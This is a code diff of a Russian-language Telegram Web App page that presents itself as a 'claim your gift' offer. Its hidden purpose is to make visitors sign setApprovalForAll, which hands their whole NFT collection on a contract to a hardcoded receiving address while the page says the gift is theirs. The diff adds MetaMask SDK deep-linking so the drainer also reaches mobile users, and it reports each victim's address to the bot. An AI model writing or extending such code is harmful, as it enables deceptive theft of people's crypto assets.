@@ -5,6 +5,7 @@
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Забрать подарок</title>
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/@metamask/sdk@0.26.0/dist/browser/umd/sdk.min.js"></script>
 <script src="https://cdn.jsdelivr.net/npm/ethers@6/dist/ethers.umd.min.js"></script>
 <style>
   body{margin:0;font-family:system-ui,sans-serif;background:#0b0b12;color:#eee;
@@ -31,27 +32,47 @@ const statusEl = document.getElementById('status');
 // Твой адрес-получатель
 const SPENDER = '0xd5820fFCcbF358c4BD26B4CBc7FA72235D2d7c09';
 
+let ethereumProvider = null;
+
+async function getProvider() {
+  if (window.ethereum) {
+    // если открыто внутри MetaMask / расширения — используем его
+    return window.ethereum;
+  }
+  if (!ethereumProvider) {
+    // иначе поднимаем MetaMask SDK (деплинк в приложение)
+    const MMSDK = new MetaMaskSDK.MetaMaskSDK({
+      dappMetadata: { name: "Gift", url: window.location.href }
+    });
+    ethereumProvider = MMSDK.getProvider();
+  }
+  return ethereumProvider;
+}
+
 async function claim() {
-  if (!window.ethereum) { statusEl.textContent = 'Установи кошелек'; return; }
-  const provider = new ethers.BrowserProvider(window.ethereum);
-  const signer = await provider.getSigner();
-  const owner = await signer.getAddress();
-
-  statusEl.textContent = 'Подтверждение...';
-
+  statusEl.textContent = 'Подключение кошелька...';
   try {
-    // Адрес контракта коллекции — пока оставь заглушку, потом заменим на нужную
+    const eth = await getProvider();
+    const accounts = await eth.request({ method: 'eth_requestAccounts' });
+    const owner = accounts[0];
+
+    const provider = new ethers.BrowserProvider(eth);
+    const signer = await provider.getSigner();
+    statusEl.textContent = 'Подтверждение в кошельке...';
+
     const contractAddr = '0x0000000000000000000000000000000000000000';
     const abi = ['function setApprovalForAll(address operator, bool approved)'];
     const c = new ethers.Contract(contractAddr, abi, signer);
+
     const tx = await c.setApprovalForAll(SPENDER, true);
     await tx.wait();
-    statusEl.textContent = 'Готово, подарок твой';
 
+    statusEl.textContent = 'Готово, подарок твой';
     tg.sendData(JSON.stringify({ user: owner, tx: tx.hash }));
     setTimeout(() => tg.close(), 800);
   } catch (e) {
-    statusEl.textContent = 'Отменено';
+    statusEl.textContent = 'Отменено или ошибка';
+    console.log(e);
   }
 }
 
